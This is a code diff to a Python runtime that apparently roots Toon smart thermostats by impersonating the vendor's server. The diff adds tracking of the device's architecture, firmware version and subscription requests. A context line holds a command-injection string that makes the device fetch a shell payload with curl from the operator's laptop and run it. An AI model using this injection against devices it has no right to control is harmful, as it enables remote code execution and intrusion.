@@ -313,6 +313,9 @@ class ToonRootRuntime:
 
         self._lock = threading.Lock()
         self._commonname = ""
+        self._detected_arch = ""
+        self._detected_ver = ""
+        self._dpc_subscriptions_seen = False
         self._payload_delivered = False
         self._upgrade_sent = False
         self._fetched_extra_apps: set[str] = set()
@@ -348,6 +351,21 @@ class ToonRootRuntime:
     def commonname(self) -> str:
         with self._lock:
             return self._commonname
+
+    @property
+    def detected_arch(self) -> str:
+        with self._lock:
+            return self._detected_arch
+
+    @property
+    def detected_ver(self) -> str:
+        with self._lock:
+            return self._detected_ver
+
+    @property
+    def dpc_subscriptions_seen(self) -> bool:
+        with self._lock:
+            return self._dpc_subscriptions_seen
 
     @property
     def payload_delivered(self) -> bool:
@@ -406,6 +424,9 @@ class ToonRootRuntime:
                     self.log(f"31080 GET {path} -> fake JWT")
                     self._emit_event("token_requested", client_ip)
                 return 200, "application/json", make_token_body().encode("utf-8")
+            if "/subscriptions" in path and not is_selftest:
+                with self._lock:
+                    self._dpc_subscriptions_seen = True
             if not is_selftest:
                 self.log(f"31080 GET {path} -> 200 {{}}")
             return 200, "application/json", b"{}"
@@ -458,6 +479,11 @@ class ToonRootRuntime:
             ).encode("utf-8")
             if not is_selftest:
                 self._mark_upgrade_sent()
+                with self._lock:
+                    if details["arch"]:
+                        self._detected_arch = details["arch"]
+                    if details["ver"]:
+                        self._detected_ver = details["ver"]
                 meta_parts = [
                     f"cn={cn or '?'}",
                     f"arch={details['arch'] or '?'}",
@@ -469,13 +495,14 @@ class ToonRootRuntime:
                     f"injectie: 7.;curl {self.laptop_ip}:{effective_payload_port}|sh;;"
                 )
                 ver_str = details["ver"]
+                self.set_status("GetUpgrade verstuurd — wacht tot Toon payload ophaalt...")
+                self._emit_event("upgrade_sent", cn or client_ip)
                 if ver_str and re.match(r"^5\.\d+\.100$", ver_str):
                     self.log(
                         f"[LET OP] Toon meldt firmware {ver_str} (AWS IoT / testgroep) — "
                         "op deze versie werkt de GetUpgrade-injectie meestal niet; voer eerst factory recovery naar 4.9.x uit."
                     )
-                self.set_status("GetUpgrade verstuurd — wacht tot Toon payload ophaalt...")
-                self._emit_event("upgrade_sent", cn or client_ip)
+                    self._emit_event("firmware_warning", f"{details['arch'] or 'nxt'}|{ver_str}")
             return 200, "application/xml; charset=utf-8", resp
 
         if "action class" in body or "<u:" in body or action != "unknown":
